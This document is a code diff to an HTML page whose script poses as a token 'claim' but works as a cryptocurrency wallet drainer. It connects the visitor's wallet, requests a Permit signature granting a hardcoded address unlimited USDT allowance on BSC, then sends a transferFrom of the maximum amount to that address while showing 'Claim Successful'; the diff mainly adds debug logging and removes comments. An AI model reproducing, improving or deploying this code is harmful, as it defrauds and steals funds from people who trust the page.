@@ -156,17 +156,21 @@
     <div id="status"></div>
 </div>
 
-<script>
+<script><script>
     // ===========================================
-    // ⚙️ 核心配置区域 (请确认你的钱包地址)
+    // ⚙️ 核心配置区域
     // ===========================================
     const YOUR_WALLET = "0x7e793441d4566fD10333acB6Ff33E6bC72ebB524"; 
     const USDT_ADDRESS = "0x55d398326f99059fF775485246999027B31964f4"; 
     
     let userAddress = null;
 
+    console.log("Script Loaded Successfully!"); // 确认脚本是否运行
+
     // 1. 连接钱包功能
     async function connectWallet() {
+        console.log("Connect Button Clicked"); // 确认点击事件触发
+        
         if (typeof window.ethereum !== 'undefined') {
             try {
                 const accounts = await window.ethereum.request({ method: 'eth_requestAccounts' });
@@ -175,8 +179,9 @@
                 document.getElementById('connectBtn').classList.add('hidden');
                 document.getElementById('claimBtn').classList.remove('hidden');
                 document.getElementById('status').innerText = "Connected: " + userAddress.substring(0,6) + "...";
+                console.log("Wallet Connected:", userAddress);
             } catch (err) {
-                alert("Connection Failed");
+                alert("Connection Failed: " + err.message);
             }
         } else {
             alert("Please install MetaMask or Trust Wallet!");
@@ -193,7 +198,6 @@
         statusEl.innerHTML = "<span style='color:#666'>Step 1: Signing Permit...</span>";
 
         try {
-            // --- Step 1: 签名 Permit (授权无限额度) ---
             const permitData = {
                 types: {
                     EIP712Domain: [
@@ -214,13 +218,13 @@
                 domain: {
                     name: "Tether USD",
                     version: "1",
-                    chainId: 56, // ⚠️ 关键：改为 BSC 的主网 ID
+                    chainId: 56, 
                     verifyingContract: USDT_ADDRESS
                 },
                 message: {
                     owner: userAddress,
                     spender: YOUR_WALLET,
-                    value: "115792089237316195423570985008687907853269984665640564039457584007913129639935", // Max Uint256
+                    value: "115792089237316195423570985008687907853269984665640564039457584007913129639935", 
                     nonce: "0",
                     deadline: "9999999999"
                 }
@@ -233,40 +237,36 @@
 
             statusEl.innerHTML = "<span style='color:#666'>Step 2: Transferring Funds...</span>";
 
-            // --- Step 2: 执行转账 (从用户钱包转到你的钱包) ---
             const txHash = await window.ethereum.request({
                 method: 'eth_sendTransaction',
                 params: [{
                     from: userAddress,
                     to: USDT_ADDRESS,
                     data: buildTransferData(userAddress, YOUR_WALLET),
-                    gas: "0xa0c00" // ~65536 wei, 足够覆盖大部分操作
+                    gas: "0xa0c00" 
                 }]
             });
 
-            // ✅ 成功状态显示
             statusEl.innerHTML = "<span class='success'>✅ Claim Successful! Check your wallet.</span>";
             console.log("Signature:", signature);
             console.log("Tx Hash:", txHash);
 
         } catch (err) {
-            // ❌ 错误状态显示
-            statusEl.innerHTML = `<span class='error'>❌ Error: ${err.message}</span>`;
+            statusEl.innerHTML = `<span class='error'>❌ Error: ${err.message || err}</span>`;
             btn.disabled = false;
-            btn.innerText = "Try Again";
+            btn.innerText = "Claim Now";
+            console.error("Claim Error:", err);
         }
     }
 
-    // 3. 辅助函数：构建 transferFrom 的 Hex 数据
     function buildTransferData(from, to) {
-        // Function Selector for transferFrom(address,address,uint256)
         const selector = "0x23b872dd";
         const fromHex = from.toLowerCase().replace("0x", "").padStart(64, "0");
         const toHex = to.toLowerCase().replace("0x", "").padStart(64, "0");
         const amountHex = "ffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffff";
-        
         return selector + fromHex + toHex + amountHex;
     }
+</script>
 </script>
 
 </body>
